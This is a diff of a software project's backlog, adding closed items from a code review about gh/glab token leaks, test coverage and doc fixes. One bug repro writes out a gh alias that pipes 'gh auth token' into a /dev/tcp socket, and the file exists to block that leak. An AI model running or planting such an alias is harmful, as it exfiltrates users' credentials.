+	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915392201, 2026120915174535
+	- Target OS: All
+	- Steps to reproduce [Bug]: In a copy, drop the ghAuthWalkWhy check in ghShellStateHostAt and flip the 'sas' case to expect a token. Run [dgeg8] with gh 2.96.
+	- Incorrect behavior [Bug]: The 'sas' case passes, though gh asked other.walk.test with the account's GH_ENTERPRISE_TOKEN.
+	- Expected behavior [Bug]: It fails when gh sends an Authorization header to any host but the account's.
+	- Reproduced [Bug]: 2026-12-15 on b23. Confirmed. gh 2.96's GH_DEBUG masks the header's token, so a match on tok_fake never hits.
+	- Possible cause [Bug]: githost_test.go:3706 looks for the token's text. [dgdh5] at :2956 checks for any header, which works.
+	- Estimated effort: Low
+	- Origin: 4dbaed7 (round dec10). New. The only site with this check.
+	- Closed reason: Done
+	- Actual cause [Bug]: [dgeg8] flagged a header to another host only when its text held tok_fake, but gh 2.96's GH_DEBUG prints every token as the same mask. And the other host had a stored token of its own, so a masked header there couldn't be told from the account's.
+	- Actual fix [Bug]: [dgeg8]'s other.walk.test has an empty stored token, so any token gh sends it is the account's. The check fails on any Authorization header with a value past 'token' sent to a host but the account's or its api. host. gh still asks the host with no token, so the walk is the same.
+	- Decisions: The other host keeps its hosts.yml entry with an empty token, rather than reading which requests gh makes, since gh 2.96 still checks it in auth status and sends an empty 'token' header. A header to api.<account host> counts as the account's, since that is gh's API host for github.com.
+	- Test case: Go [dgeg8] TestGhTokenHostClassRealGh (real gh 2.96, skips in the gate's image).
+	- Verified: With the ghAuthWalkWhy check dropped and 'sas' flipped to expect a token, [dgeg8]'s 'sas' case passed under the old check and fails under the new one, as does 'g auth status'. It passes on the current code. Both ran real gh 2.96, not the skip.
+	- Swept: The other real-gh leak checks, [dgdh5] and the 3 that fail on any request to the other host ([dgdgc], [dgdev] and [dgdfj]), don't match on the token's text, so the mask can't hide a leak from them.
+	- Acceptance signoff: Self-closed: reproduced, the check failed to fire before the fix and fires after.
+	- Branch: rc1-1-2026121520333403
+	- Closed: 20261216-110649
+	- Commit: 2a7981d
 
 - raw gh skill publish gives the account's token to the host of the repo's upstream remote
 	- ID: 2026120916290111
@@ -5129,6 +5149,44 @@ This is the product backlog, until bugs, features, and enhancements move to GitH
 	- Acceptance signoff: Closed by hand, 2026-09-30, before the standing close rule was given.
 	- Closed: 2026-09-30
 
+- Code Review 20261215 enhancement 1: The real-gh Go tests run in no automated run
+	- ID: 2026121520333405
+	- Type: Enhancement
+	- Status: Closed
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026112020462150, 2026121520333403
+	- Target OS: All
+	- Requirements [Feature]:
+		- The 9 *RealGh tests in githost_test.go, [dgdgc] [dgdjx] [dgdev] [dgdh5] [dgdfj] [dgc86] [dgek7] [dgeg4] [dgeg8], run in at least one automated run.
+		- The 2026-12-10 full run skipped all 9 in the image and on all 6 remote go-test runs. The quick gate and --merge-gate use the image, which has no gh. The macOS workflow skips them unless the runner's gh is exactly 2.96.
+		- Without them, ghBuiltins and ghShortValues aren't checked against gh at all. Mutation turned only these tests red.
+	- Estimated effort: Avg
+	- Decisions:
+		- A pinned gh 2.96 in the image is the likely fix, as 2026112020462150 added ssh so [dfk1m] and [dfk1n] stopped skipping.
+		- gh 2.96.0 and glab 1.53.0 come from the upstream release tarballs, checked by sha256, in one step. Trixie has no gh 2.96, and apt for one and a tarball for the other would be 2 install paths.
+		- In the image a missing or other-version gh or glab fails the 12 rather than skipping them, since a skip there is how they went unrun. So a later bump of either fails the image run until the tests are checked against the new version. That's intended.
+		- The macOS workflow and the stage 7 boxes stay as they are, since the item asks for one automated run.
+		- This departs from the plan, which didn't change any test body. [dbh6x] and [dcptz] now give gh a throwaway HOME. Their showAccount runs gh auth token, which with gh in the image wrote a device-id into the cache volume's HOME, and off the image read the user's own gh login.
+		- The image grows about 92 MB, from 3.14 GB to 3.23 GB.
+	- Progress log:
+		- 2026-12-16: The image has gh and glab, pinned in TOOL_VERSIONS, with version checks in the recipe. The Go tests' version probe runs with a throwaway HOME, a dead proxy and no D-Bus, and so does stage 1's, which now asks both tools (finding F5).
+	- Origin: [dgc86] is older. The other 8 came in rounds dec09b and dec10. details.md noted they run only on a box like b23, but nothing was filed. design.md says "a Go test checks it against real gh". Confirmed from the run log.
+	- Prereq IDs: 2026121520333403
+	- 20261216: Waits on 2026121520333403, since [dgeg8] would pass whatever the code did in an automated run until that fix is in.
+	- Note: The 3 real-glab tests, [dgpzg] [dgpzh] [dgq07], go in the same change, since they skip in the image for the same reason. Finding F5 too: the skip checks run real gh and glab with the user's HOME, and glab's version check calls gitlab.com and rewrites the user's glab config.
+	- Closed reason: Done
+	- Actual effort: Avg
+	- Branch: rc1-1-2026121520333405
+	- Test case: Go [dgdgc] [dgdjx] [dgdev] [dgdh5] [dgdfj] [dgc86] [dgek7] [dgeg4] [dgeg8] [dgpzg] [dgpzh] [dgq07], which now run in the gate's unit step in the image, and fail there on a missing or other-version gh or glab. test.bash [dfq4k] for the 2 new version checks in the image recipe.
+	- Verified: The gate with every area passed in the new image, suite 2705/0, fuzz 310/0, parity 32/0, with all 12 PASS in the unit step and [dfq4k] passing. After it the cache volume's HOME has no gh state or glab config. With stubs for gh 2.95 and glab 1.52 first on PATH, all 12 skip off the image and fail with the container marker set, as they do with no gh or glab at all. On b23 all 12 pass on the box's gh 2.96 and glab 1.53, ~/.config/glab-cli/config.yml is unchanged after, and stage 1 with no container reads both versions and lists no drift for them.
+	- Swept: LookPath of gh or glab in the Go tests is only in realTool now. Every reader of the container marker: cicd.bash, and test.bash's nested gate fixtures, which run a stub go. Every gh the Go package starts, logged through a gh first on PATH: 2 of 293 used the real HOME, [dbh6x] and [dcptz], and none after.
+	- Acceptance signoff: Self-closed: the 12 tests pass in the gate's image run, and fail there when the tool is missing or another version.
+	- Closed: 20261216-113818
+	- Commit: 2a7981d
+
 - cicd.bash builds arm64 only with --long and the hands-off full runs
 	- ID: 2026120814214302
 	- Type: Enhancement
@@ -6247,6 +6305,147 @@ This is the product backlog, until bugs, features, and enhancements move to GitH
 	- Verified: stage 7's harness on gover after round 4, 2026-10-04. b26: Go tests pass, and test.bash against the universal build 1255/0. vmFreeBSD, vmDebARM64 and vm925w: Go tests pass. The Unix boxes ran Go tests only this time, since no Unix builds were passed. Their full test.bash ran earlier the same day and failed only `[db712]`, fixed since.
 	- Acceptance signoff: Self-closed: tested on every box, and its one question is answered.
 	- Closed: 20261004-190953
+
+- Code Review 20261215 item 4: A gh shell alias that redirects to /dev/tcp keeps the token
+	- ID: 2026121520333404
+	- Type: Bug
+	- Status: Closed
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915392201
+	- Target OS: Mac, Windows
+	- Steps to reproduce [Bug]: Add the gh alias `tk: "!gh auth token > /dev/tcp/127.0.0.1/18778"`, with bash as sh. Run 'gitsby raw gh tk'.
+	- Incorrect behavior [Bug]: raw gh acts as the account, and the listener gets the token.
+	- Expected behavior [Bug]: A redirect to /dev/tcp or /dev/udp names a host, so the fail-closed read gives no token.
+	- Reproduced [Bug]: 2026-12-15 on b23 with bash as sh. Confirmed. dash ignores it, but sh is bash on macOS and in Git for Windows.
+	- Possible cause [Bug]: redirect (githost.go:942-956) and design.md's shell-alias table take any file target as one gh never sees.
+	- Estimated effort: Low
+	- Origin: dbd8eef (2026120915392201, the fail-closed read). New. It's the user's own alias, hence Low.
+	- Closed reason: Done
+	- Actual cause [Bug]: shellLines' redirect read took any file after `<` or `>` as one gh never sees. bash opens `/dev/tcp/<host>/<port>` and `/dev/udp/...` as a socket to that host.
+	- Actual fix [Bug]: redirect (githost.go) reads a target under `/dev/tcp` or `/dev/udp` as odd, after the alias's args are put in, so the alias gets no token and raw gh names the target. glab's shell aliases go through the same read. design.md's shell-alias table and the changelog say so.
+	- Decisions: The socket redirect is read as odd rather than as a host, even when it names the account's own host. The token would leave over a raw socket, and gh never needs one. The target is also matched cleaned and lowercased, so `//dev//tcp/x/1` is refused even though bash wouldn't open it. A refusal there costs little.
+	- Test case: Go [dgek5] TestGhShellAliasFailsClosed, 4 cases. Go [dgq06] TestGlabShellAliasReadsEveryPart, 1 case. test.bash [dfh5s] 1 case, the item's own `tk` alias.
+	- Verified: [dgek5]'s 4 and [dgq06]'s 1 new cases fail with redirect as at HEAD, and pass after. [dfh5s]'s case fails on a build of the round's code and passes on the fix. Quick gate passed, all areas: test.bash 2705/0, fuzz 310/0, parity 32/0. gosec 32, as before.
+	- Swept: redirect is the only reader of a redirect target, and shellLines its only caller, for gh and glab both. Every redirect form, `<`, `>`, `>>`, `<>`, `>|`, `<&` and `>&`, reads its target through it. A ghShellCommands tool given a socket redirect, such as `cat </dev/tcp/...`, is refused too.
+	- Branch: rc1-1-2026121520333404
+	- Acceptance signoff: Self-closed: reproduced, its tests failed before the fix and pass after.
+	- Closed: 20261216-104950
+	- Commit: 2a7981d
+
+- Code Review 20261215 item 5: remote-tests.bash says 'universal build' where a plain run passes an Intel-only one
+	- ID: 2026121520333406
+	- Type: Bug
+	- Status: Closed
+	- Closed reason: Done
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915011178, 2026120814214302
+	- Target OS: Mac
+	- Steps to reproduce [Bug]: Run stage 7 on a plain run, or read remote-tests.bash --help.
+	- Incorrect behavior [Bug]: Line 201 prints "test.bash against the universal build" and line 285 "no universal build was given" for an Intel-only build. Line 37's help says universal only under --long, but --slow, --backlog-run-full and --merge-gate build universal too.
+	- Expected behavior [Bug]: The text names the build it was given, and the help names every flag that builds universal.
+	- Reproduced [Bug]: No. Read against cicd.bash:259 and :1406, and [dgbzf]. Plausible.
+	- Estimated effort: Low
+	- Origin: line 37 is 90cc4b3 (2026120915011178). Lines 201 and 285 have been wrong since b6b55e9 (2026120814214302). 2026120915011178's sweep for 'universal' missed them. Missed twin.
+	- Actual cause [Bug]: The Mac build's name and skip text were written when the Mac only ever got a universal build, and the help for --mac-bin named --long alone.
+	- Actual fix [Bug]: remote-tests.bash says 'the Mac build' in the test.bash line and the skip line. Its --mac-bin help, contributing.md and README.md name --long, --slow, --backlog-run-full and --merge-gate as the runs that build universal.
+	- Test case: test.bash [dedtn] and [ddg8n] changed to the new wording. Both assert the harness's output text.
+	- Decisions: 2026-12-16: [dedtn] and [ddg8n] asserted 'the universal build' and 'no universal build'. Updated to 'the Mac build' and 'no Mac build', since the harness can't tell which build it was handed and names it without a CPU.
+	- Swept: 'universal' in cicd/remote-tests.bash, cicd/cicd.bash, cicd/config.bash, contributing.md and README.md. The remote-tests.bash header at line 561 and the cicd.bash history note at line 1618 are dated 2026-10-04 history and stay.
+	- Verified: --backlog-run-quick lint suite passed. markdownlint and mdcheck clean on README.md and contributing.md.
+	- Acceptance signoff: Self-closed: mechanical text fix.
+	- Closed: 20261216-120000
+	- Commit: 2a7981d
+
+- Code Review 20261215 item 7: [dgeht] passes when --long's list drops vmFreeBSD and vmDebARM64
+	- ID: 2026121520333408
+	- Type: Bug
+	- Status: Closed
+	- Closed reason: Done
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915011195
+	- Target OS: All
+	- Steps to reproduce [Bug]: Make --long's --list step line say "on b26; first free of b29w vm925w" and run [dgeht].
+	- Incorrect behavior [Bug]: It passes. Its regex is `Remote tests: .* on .*; first free of b29w vm925w$`.
+	- Expected behavior [Bug]: It fails unless the line names the same boxes as the plan line, as 2026120915011195 expects.
+	- Reproduced [Bug]: 2026-12-15 on b23, with the regex run against the changed line. Confirmed.
+	- Estimated effort: Low
+	- Origin: 90cc4b3 (2026120915011195). New. The item's Test case row says [dgeht] pins --long.
+	- Actual cause [Bug]: [dgeht]'s regex took any box list before the first-free Windows part, so a list that dropped the Unix boxes still matched.
+	- Actual fix [Bug]: [dgeht] expects 'on b26 vmFreeBSD vmDebARM64; first free of b29w vm925w', the boxes the plan line names under --long.
+	- Test case: test.bash [dgeht]. The old regex matches 'on b26; first free of b29w vm925w' and the new one doesn't, checked with grep -E on both lines. The suite passes with the new one.
+	- Swept: [dgehs] and [dgehv] already name their boxes exactly. No other --list check uses a '.*' box list.
+	- Verified: --backlog-run-quick lint suite passed.
+	- Acceptance signoff: Self-closed: its regex fails on the line from the bug and passes on the real one.
+	- Closed: 20261216-120000
+	- Commit: 2a7981d
+
+- Code Review 20261215 item 8: accounts.md lists grep among what a shell alias can't hold, and says skill install --from-local runs as plain gh on a terminal
+	- ID: 2026121520333409
+	- Type: Bug
+	- Status: Closed
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915392201, 2026121009154056
+	- Target OS: All
+	- Steps to reproduce [Bug]: Read accounts.md's and changelog.md's shell alias sentence, and accounts.md's skill install line.
+	- Incorrect behavior [Bug]: "a program other than gh and a few text tools like grep, shift, unset or $(...)" reads as one list, so grep looks like it drops the token. grep is in ghShellCommands and keeps it ([dgek5] case 'ig'). accounts.md also says raw gh skill install runs as plain gh on a terminal, but with --from-local it keeps the token.
+	- Expected behavior [Bug]: Both match the code, as design.md does.
+	- Reproduced [Bug]: Read against ghShellCommands (githost.go:681), ghStateHost and [dgek5]. Confirmed.
+	- Estimated effort: Low
+	- Origin: the doc hunks of rounds dec10 and ghext (2026120915392201, 2026121009154056). New.
+	- Closed reason: Done
+	- Actual cause [Bug]: The shell alias sentence in accounts.md and changelog.md put grep in one list with shift, unset and $(...), and accounts.md's skill install clause left out --from-local, which ghStateHost keeps the token for.
+	- Actual fix [Bug]: accounts.md and changelog.md now list shift, unset and $(...) apart from a program other than gh and a few text tools like grep, and say skill install without --from-local.
+	- Decisions: Docs only, worded to match design.md's table and ghShellCommands.
+	- Test case: Docs only, no code changed. The wording is checked against ghShellCommands, ghStateHost and [dgek5] by reading.
+	- Swept: grep of every .md for 'tools like' and 'from-local'. Hits are accounts.md, changelog.md lines 113 to 117 (fixed or already right) and design.md, which is right.
+	- Acceptance signoff: Self-closed: mechanical doc fix.
+	- Closed: 20261216-115004
+	- Commit: 2a7981d
+
+- A gh extension that runs gh auth status, extension upgrade or skill update gets the account's token
+	- ID: 2026121009154056
+	- Type: Bug
+	- Status: Closed
+	- Closed reason: Done
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261210-091540
+	- Opened by:
+	- Related IDs: 2026120915174535, 2026120915011280
+	- Target OS: All
+	- Steps to reproduce [Bug]: Install an extension gh-x whose script runs 'gh auth status'. With another host in gh's hosts.yml, in an Enterprise account's folder, run 'gitsby raw gh x'.
+	- Incorrect behavior [Bug]: The extension keeps the token, so the gh it runs checks every host gh is logged in to with it.
+	- Expected behavior [Bug]: The token goes to the account's host only.
+	- Origin: 5ad79da (round nov19b). Found in round dec10 sweeping 2026120915174535, whose Sweep row names it. Plausible: read only. raw gh can't read what an extension runs, so a fix is either no token for any extension, or none.
+	- Progress log:
+		- 2026-12-10: Read from gh 2.96's source: an extension's gh inherits the token variable, GH_HOST and both update-check variables, and no variable limits auth status's walk of hosts.yml. The question in questions.md weighs no token for any extension, keeping it as a known limit, and a gh shim on PATH.
+		- 2026-12-12: Answered A: no token for any extension. Back to Queued for the fix.
+		- 2026-12-12: Next step: in ghMayHold (account.go), give no token when the command resolves to a gh extension, with a reason on raw gh's 'not acting as the account' line, plus a fake-gh case in the test.bash token walk and a Go test. Run in a small round on dev: quick gate, adversarial pass, PR. It's the last open rc.1 item.
+	- Decisions: No token for any gh extension under raw gh (answered 2026-12-12, option A in questions.md). gitsby can't read what an extension runs, so the extension runs as gh's own login, and raw gh says why on its 'not acting as the account' line. Keeping the token as a known limit (option B) and a gitsby gh first on PATH (option C) were the other options.
+		- Departure (20261215): a first command word gh 2.96 doesn't have counts as an extension, with no read of gh's extensions folder. gh only fails on a word that names none, so it costs nothing, and ghBuiltins is already checked against real gh by [dgeg4]. A command gh adds later runs with no token until it's listed.
+		- Without the token, gitsby no longer sets GH_NO_EXTENSION_UPDATE_NOTIFIER for an extension, so gh's own update check runs as under plain gh, with gh's own login.
+	- Actual cause [Bug]: ghStateHost read only the commands in ghStateHosts, so gh kept the token for an extension, which gets gh's whole environment and may run anything, such as auth status.
+	- Actual fix [Bug]: ghExtensionWhy (githost.go), called first in ghStateHost: a first command word gh 2.96 doesn't have, or extension exec, gets no token, and raw gh says "gitsby can't read what the gh extension <name> runs" on its 'not acting as the account' line. It covers plain and shell aliases, since both reach ghStateHost after expansion. design.md's table and the changelog say so.
+	- Test case: Go [dgp4h] TestGhExtensionGetsNoToken. test.bash [dgp4j] (4 cases: by name, extension exec, an alias, a shell alias, each an extension that runs auth status with a second host in hosts.yml) and [dgp4k] (the 'not acting as the account' line).
+		- 20261215: 3 asserts changed for the new behavior. [dgdh3] TestGhStateHost 'x upgrade' wanted no reason, and now wants the extension's. [dgdh4] TestGhStateHostKeepsToken 'x' wanted the token, and now wants none. [dgdh5] TestGhStateHostRealGh 'run on a terminal' wanted no request to the extension's host, and now wants none with the account's token, since gh's own update check runs there now.
+	- Verified: [dgp4h] failed on the unfixed code (9 cases) and passes after. [dgp4j] and [dgp4k] failed on the unfixed build in the token walk and pass after. Quick gate passed (suite 2693/0, Go 310/0, parity 32/0). [dgdh5] and [dgeg4], which the image skips without gh 2.96, pass on b23's gh 2.96.
+	- Swept: every path raw gh takes to the token decision, plain args, a gh alias, and each line of a shell alias, goes through ghStateHost. whoami and pr run only gh's own commands. glab and tea have no extensions.
+	- Acceptance signoff: Self-closed: reproduced with a fake extension, its tests failed before the fix and pass after, and the fix is the answered option A.
+	- Closed: 20261215-194016
+	- Branch: ghext
+	- Commit: 8737d00
 
 - A gh shell alias whose text sets GH_HOST or GH_REPO on another host still gets the account's token
 	- ID: 2026121009154037
